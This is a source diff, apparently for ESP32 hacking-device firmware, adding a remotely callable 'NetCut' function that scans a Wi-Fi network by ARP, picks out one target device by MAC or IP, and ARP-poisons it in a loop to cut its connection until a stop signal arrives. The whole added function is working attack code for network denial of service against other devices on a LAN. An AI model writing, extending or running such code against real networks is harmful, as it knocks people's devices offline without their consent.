@@ -420,6 +420,70 @@ void netcutResumeAll() {
 }
 
 // ============================================
+// COMPANION API: headless single-target cut
+// Scans ARP (band-independent: works across the AP's 2.4/5GHz bridge),
+// finds targetIp, ARP-poisons ONLY that device until the companion stop
+// (EscPress, set by wifiApiStop()), then restores it. No TFT menus / button
+// input. Returns true if the target was found and cut.
+// ============================================
+extern bool wifiApiStopRequested(); // dedicated API stop flag (menu clears EscPress/returnToMenu)
+bool netcutApiCutTarget(const String &target) {
+    if (!WiFi.isConnected()) {
+        Serial.println("[NetCut-API] not connected");
+        return false;
+    }
+    // The companion app targets netcut by MAC (how NetCut identifies a host);
+    // also accept a dotted-quad IP. Pick the match mode from the arg shape.
+    IPAddress tgtIp;
+    bool byIp = tgtIp.fromString(target);
+    String tgtMac = target;
+    tgtMac.toLowerCase();
+
+    int found = netcutScanDevices(); // populates s_devices + gateway MAC
+    if (found == 0 || !s_gwMacValid) {
+        Serial.printf("[NetCut-API] scan found %d devices, gwValid=%d\n", found, s_gwMacValid);
+        return false;
+    }
+
+    int idx = -1;
+    for (int i = 0; i < s_deviceCount; i++) {
+        if (byIp) {
+            if (s_devices[i].ip == tgtIp) { idx = i; break; }
+        } else {
+            String m = s_devices[i].macStr;
+            m.toLowerCase();
+            if (m == tgtMac) { idx = i; break; }
+        }
+    }
+    if (idx < 0) {
+        Serial.printf("[NetCut-API] target %s not in ARP range\n", target.c_str());
+        return false;
+    }
+
+    Serial.printf(
+        "[NetCut-API] CUT %s (ip %s)\n", s_devices[idx].macStr.c_str(), s_devices[idx].ip.toString().c_str()
+    );
+    s_devices[idx].isCut = true;
+    netcutPoisonDevice(idx, 20); // instant burst
+
+    unsigned long lastPoison = millis();
+    // wifiApiStopRequested(): the reliable stop signal from this API task — the menu
+    // loop clears EscPress/returnToMenu every frame so those alone can miss it.
+    while (!check(EscPress) && !returnToMenu && !wifiApiStopRequested()) {
+        if (millis() - lastPoison > NETCUT_ARP_INTERVAL_MS) {
+            lastPoison = millis();
+            netcutPoisonDevice(idx, 1);
+        }
+        vTaskDelay(pdMS_TO_TICKS(10));
+    }
+
+    s_devices[idx].isCut = false;
+    netcutRestoreDevice(idx);
+    Serial.printf("[NetCut-API] RESTORED %s\n", s_devices[idx].macStr.c_str());
+    return true;
+}
+
+// ============================================
 // VIP TOGGLE
 // ============================================
 void netcutToggleVip(int idx) {
